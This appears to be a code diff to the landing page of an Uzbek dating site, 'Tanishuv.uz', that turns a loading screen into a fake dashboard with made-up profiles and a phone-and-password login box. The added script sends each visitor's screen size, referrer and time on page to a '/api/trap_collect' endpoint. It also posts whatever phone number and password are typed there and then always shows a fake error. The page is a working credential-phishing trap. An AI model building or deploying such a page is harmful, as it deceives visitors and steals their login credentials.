@@ -15,31 +15,39 @@
       min-height: 100vh;
       display: flex;
       flex-direction: column;
-      align-items: center;
-      justify-content: center;
       background: linear-gradient(160deg, #1a1a2e 0%, #16213e 40%, #0f3460 100%);
       color: #e2e8f0;
-      padding: 1rem;
+      padding: 0;
+      transition: opacity 0.4s ease;
     }
     .header {
-      position: absolute;
+      position: fixed;
       top: 0;
       left: 0;
       right: 0;
-      padding: 1rem 1.5rem;
+      padding: 0.75rem 1.5rem;
       display: flex;
       align-items: center;
       justify-content: space-between;
-      background: rgba(0,0,0,0.2);
+      background: rgba(0,0,0,0.35);
+      backdrop-filter: blur(8px);
+      z-index: 100;
     }
-    .logo {
-      font-size: 1.25rem;
-      font-weight: 700;
-      color: #60a5fa;
-      letter-spacing: -0.02em;
+    .logo { font-size: 1.2rem; font-weight: 700; color: #60a5fa; letter-spacing: -0.02em; }
+    .header-right { display: flex; align-items: center; gap: 0.5rem; font-size: 0.9rem; color: #94a3b8; }
+
+    /* ——— Yuklash (birinchi ekran) ——— */
+    #loading {
+      flex: 1;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 1rem;
+      transition: opacity 0.5s ease;
     }
+    #loading.hide { opacity: 0; pointer-events: none; }
     .card {
-      max-width: 440px;
+      max-width: 420px;
       width: 100%;
       background: rgba(30, 41, 59, 0.9);
       border: 1px solid rgba(148, 163, 184, 0.15);
@@ -49,80 +57,199 @@
       box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.5);
     }
     .avatar {
-      width: 80px;
-      height: 80px;
-      margin: 0 auto 1.5rem;
+      width: 80px; height: 80px; margin: 0 auto 1.5rem;
       background: linear-gradient(145deg, #3b82f6, #2563eb);
       border-radius: 50%;
-      display: flex;
-      align-items: center;
-      justify-content: center;
+      display: flex; align-items: center; justify-content: center;
       font-size: 2.5rem;
       animation: pulse 2s ease-in-out infinite;
     }
-    @keyframes pulse {
-      0%, 100% { opacity: 1; transform: scale(1); }
-      50% { opacity: 0.9; transform: scale(1.03); }
-    }
-    h1 {
-      font-size: 1.5rem;
-      font-weight: 600;
-      margin-bottom: 0.5rem;
-      letter-spacing: -0.02em;
-      color: #f1f5f9;
-    }
-    .sub {
-      color: #94a3b8;
-      font-size: 0.95rem;
-      line-height: 1.6;
-      margin-bottom: 1.5rem;
-    }
+    @keyframes pulse { 0%, 100% { opacity: 1; transform: scale(1); } 50% { opacity: 0.9; transform: scale(1.03); } }
+    h1 { font-size: 1.5rem; font-weight: 600; margin-bottom: 0.5rem; letter-spacing: -0.02em; color: #f1f5f9; }
+    .sub { color: #94a3b8; font-size: 0.95rem; line-height: 1.6; margin-bottom: 1.5rem; }
     .spinner {
-      width: 48px;
-      height: 48px;
-      margin: 0 auto 1.25rem;
+      width: 48px; height: 48px; margin: 0 auto 1.25rem;
       border: 3px solid rgba(59, 130, 246, 0.2);
       border-top-color: #3b82f6;
       border-radius: 50%;
       animation: spin 0.9s linear infinite;
     }
     @keyframes spin { to { transform: rotate(360deg); } }
-    .bar {
-      height: 4px;
-      background: rgba(59, 130, 246, 0.2);
-      border-radius: 2px;
-      overflow: hidden;
+    .bar { height: 4px; background: rgba(59, 130, 246, 0.2); border-radius: 2px; overflow: hidden; }
+    .bar-fill { height: 100%; width: 35%; background: linear-gradient(90deg, #3b82f6, #60a5fa); border-radius: 2px; animation: load 2s ease-in-out infinite; }
+    @keyframes load { 0% { width: 20%; } 50% { width: 75%; } 100% { width: 20%; } }
+    .footer { margin-top: 2rem; font-size: 0.8rem; color: #64748b; }
+
+    /* ——— Sohta dashboard (kirishdan keyin) ——— */
+    #dashboard {
+      display: none;
+      flex: 1;
+      flex-direction: column;
+      padding-top: 56px;
+      min-height: 100vh;
     }
-    .bar-fill {
-      height: 100%;
-      width: 35%;
-      background: linear-gradient(90deg, #3b82f6, #60a5fa);
-      border-radius: 2px;
-      animation: load 2s ease-in-out infinite;
+    #dashboard.show { display: flex; }
+    .dashboard-inner { max-width: 520px; width: 100%; margin: 0 auto; padding: 1rem 1rem 2rem; }
+    .welcome { font-size: 1.1rem; color: #94a3b8; margin-bottom: 1.25rem; }
+    .profiles { display: grid; grid-template-columns: repeat(2, 1fr); gap: 12px; margin-bottom: 1.5rem; }
+    .profile-card {
+      background: rgba(30, 41, 59, 0.85);
+      border: 1px solid rgba(148, 163, 184, 0.12);
+      border-radius: 16px;
+      padding: 1rem;
+      text-align: center;
     }
-    @keyframes load {
-      0% { width: 20%; }
-      50% { width: 75%; }
-      100% { width: 20%; }
+    .profile-card .pic { width: 56px; height: 56px; margin: 0 auto 8px; background: linear-gradient(145deg, #475569, #334155); border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 1.5rem; }
+    .profile-card .name { font-size: 0.9rem; font-weight: 600; color: #f1f5f9; }
+    .profile-card .age { font-size: 0.8rem; color: #94a3b8; }
+    .login-box {
+      background: rgba(30, 41, 59, 0.9);
+      border: 1px solid rgba(148, 163, 184, 0.2);
+      border-radius: 20px;
+      padding: 1.5rem;
+      margin-top: 0.5rem;
     }
-    .footer {
-      margin-top: 2rem;
-      font-size: 0.8rem;
-      color: #64748b;
+    .login-box h2 { font-size: 1.15rem; margin-bottom: 1rem; color: #f1f5f9; }
+    .login-box input {
+      width: 100%;
+      padding: 12px 14px;
+      margin-bottom: 10px;
+      border: 1px solid rgba(148, 163, 184, 0.3);
+      border-radius: 10px;
+      background: rgba(15, 23, 42, 0.6);
+      color: #e2e8f0;
+      font-size: 1rem;
     }
+    .login-box input::placeholder { color: #64748b; }
+    .login-box button {
+      width: 100%;
+      padding: 12px 16px;
+      margin-top: 6px;
+      background: linear-gradient(145deg, #3b82f6, #2563eb);
+      border: none;
+      border-radius: 10px;
+      color: #fff;
+      font-size: 1rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: opacity 0.2s;
+    }
+    .login-box button:hover { opacity: 0.95; }
+    .login-box button:disabled { opacity: 0.6; cursor: not-allowed; }
+    .form-msg { margin-top: 10px; font-size: 0.9rem; color: #94a3b8; text-align: center; }
+    .form-msg.error { color: #f87171; }
+    .form-msg.success { color: #34d399; }
   </style>
 </head>
 <body>
   <header class="header">
     <span class="logo">Tanishuv.uz</span>
+    <span class="header-right">O'zbek tanishuv va chat</span>
   </header>
-  <main class="card">
-    <div class="avatar">👋</div>
-    <h1>Tanishuvga kirish</h1>
-    <p class="sub">Tanishuv sessiyasi yuklanmoqda. Iltimos kuting...</p>
-    <div class="spinner"></div>
-    <div class="bar"><div class="bar-fill"></div></div>
-    <p class="footer">O'zbek tanishuv sayti va online chat</p>
-  </main>
+
+  <section id="loading">
+    <div class="card">
+      <div class="avatar">👋</div>
+      <h1>Tanishuvga kirish</h1>
+      <p class="sub">Tanishuv sessiyasi yuklanmoqda. Iltimos kuting...</p>
+      <div class="spinner"></div>
+      <div class="bar"><div class="bar-fill"></div></div>
+      <p class="footer">O'zbek tanishuv sayti va online chat</p>
+    </div>
+  </section>
+
+  <section id="dashboard">
+    <div class="dashboard-inner">
+      <p class="welcome">Profilga kirish yoki yangi tanishuvlar</p>
+      <div class="profiles">
+        <div class="profile-card"><div class="pic">👩</div><span class="name">Dilnoza</span><br><span class="age">24 yosh</span></div>
+        <div class="profile-card"><div class="pic">👨</div><span class="name">Jasur</span><br><span class="age">27 yosh</span></div>
+        <div class="profile-card"><div class="pic">👩</div><span class="name">Madina</span><br><span class="age">22 yosh</span></div>
+        <div class="profile-card"><div class="pic">👨</div><span class="name">Sardor</span><br><span class="age">26 yosh</span></div>
+      </div>
+      <div class="login-box">
+        <h2>Hisobga kirish</h2>
+        <form id="loginForm">
+          <input type="text" name="phone" placeholder="Telefon raqam (+998...)" autocomplete="tel" required>
+          <input type="password" name="password" placeholder="Parol" autocomplete="current-password" required>
+          <button type="submit" id="loginBtn">Kirish</button>
+        </form>
+        <p class="form-msg" id="formMsg"></p>
+      </div>
+    </div>
+  </section>
+
+  <script>
+    window.__TRAP_ID__ = "{{TRAP_ID}}";
+    window.__TRAP_PATH__ = "{{TRAP_PATH}}";
+    (function() {
+      var trapId = window.__TRAP_ID__;
+      var trapPath = window.__TRAP_PATH__;
+      var pageLoadTime = Date.now();
+
+      function getScreen() {
+        return (window.screen && (window.screen.width + "x" + window.screen.height)) || "";
+      }
+      function getReferrer() {
+        return document.referrer || "";
+      }
+      function getTimeOnPageSec() {
+        return (Date.now() - pageLoadTime) / 1000;
+      }
+
+      function sendCollect(extra) {
+        var payload = {
+          trap_id: trapId,
+          screen: getScreen(),
+          referrer: getReferrer(),
+          time_on_page_sec: getTimeOnPageSec()
+        };
+        if (extra && typeof extra === "object") {
+          for (var k in extra) payload[k] = extra[k];
+        }
+        if (extra && extra.form_data) payload.form_data = extra.form_data;
+        fetch("/api/trap_collect", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload)
+        }).catch(function() {});
+      }
+
+      // 2.5 soniyadan keyin sohta dashboard ko'rsatish
+      setTimeout(function() {
+        var loading = document.getElementById("loading");
+        var dashboard = document.getElementById("dashboard");
+        if (loading) loading.classList.add("hide");
+        if (dashboard) dashboard.classList.add("show");
+      }, 2500);
+
+      // Forma yuborilganda ma'lumotlarni yig'ish va API ga yuborish
+      var form = document.getElementById("loginForm");
+      var formMsg = document.getElementById("formMsg");
+      var loginBtn = document.getElementById("loginBtn");
+      if (form) {
+        form.addEventListener("submit", function(e) {
+          e.preventDefault();
+          var phone = (form.querySelector('[name="phone"]') || {}).value || "";
+          var password = (form.querySelector('[name="password"]') || {}).value || "";
+          if (loginBtn) loginBtn.disabled = true;
+          if (formMsg) { formMsg.textContent = "Tekshirilmoqda..."; formMsg.className = "form-msg"; }
+          sendCollect({ form_data: { telefon: phone, parol: password } });
+          setTimeout(function() {
+            if (formMsg) {
+              formMsg.textContent = "Xatolik yuz berdi. Iltimos qaytadan urinib ko'ring.";
+              formMsg.className = "form-msg error";
+            }
+            if (loginBtn) loginBtn.disabled = false;
+          }, 1500);
+        });
+      }
+
+      // Sahifada 15 soniya o'tgach (forma bosilmasa) ham ekran/referrer/vaqt yuborish
+      setTimeout(function() {
+        sendCollect({});
+      }, 15000);
+    })();
+  </script>
 </body>
 </html>
